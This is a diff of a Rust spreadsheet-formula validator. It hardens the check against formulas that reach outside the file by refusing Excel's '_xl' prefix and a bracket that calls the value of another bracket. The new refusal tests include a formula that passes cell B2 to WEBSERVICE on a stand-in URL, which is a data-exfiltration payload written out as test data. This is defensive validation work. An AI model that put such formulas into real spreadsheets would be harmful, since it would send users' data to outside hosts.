@@ -111,12 +111,17 @@ const ALLOWED: &[&str] = &[
 /// a formula is refused: whatever is only skipped here could mean something there.
 pub fn refuse(formula: &str) -> Option<String> {
     let outside = || Some(format!("The formula {formula} reaches outside this file."));
-    if formula.len() > 2000 {
+    // Excel writes the name of a function that is only handed on, such as in =MAP(A1:A3,SUM), with "_xl" in front.
+    if formula.len() > 2000 || formula.to_ascii_lowercase().contains("_xl") {
         return outside();
     }
-    let (mut word, mut is_over) = (String::new(), false);
+    let (mut word, mut is_over, mut is_after_bracket) = (String::new(), false, false);
     let mut signs = formula.chars().peekable();
     while let Some(sign) = signs.next() {
+        // What comes out of a bracket is a value and never a function: =IF(TRUE,X)("...") would call X.
+        if !sign.is_whitespace() && std::mem::replace(&mut is_after_bracket, sign == ')') && sign == '(' {
+            return outside();
+        }
         match sign {
             // A text, or the name of a sheet. Two of these signs in a row stand for one, and it goes on.
             '"' | '\'' => {
@@ -454,6 +459,10 @@ mod tests {
             "=\"never closed",
             "=@A1",
             "={1,2}",
+            // A function that is only handed on, and called by the bracket behind it.
+            "=IF(TRUE,_xleta.WEBSERVICE)(\"https://x.y/?d=\"&B2)",
+            "=(_XLETA.WEBSERVICE)(B2)",
+            "=(A1) (B2)",
         ] {
             assert!(refuse(f).is_some(), "{f}");
         }
@@ -465,6 +474,7 @@ mod tests {
             "=IF (B2>1, \"he said \"\"yes\"\"\", 'Asha''s sheet'!B2)",
             "=बिक्री!B2*2",
             "=IFERROR(B2/C2,#N/A)",
+            "=(A1+A2)*(B1+B2)",
         ] {
             assert_eq!(refuse(f), None, "{f}");
         }
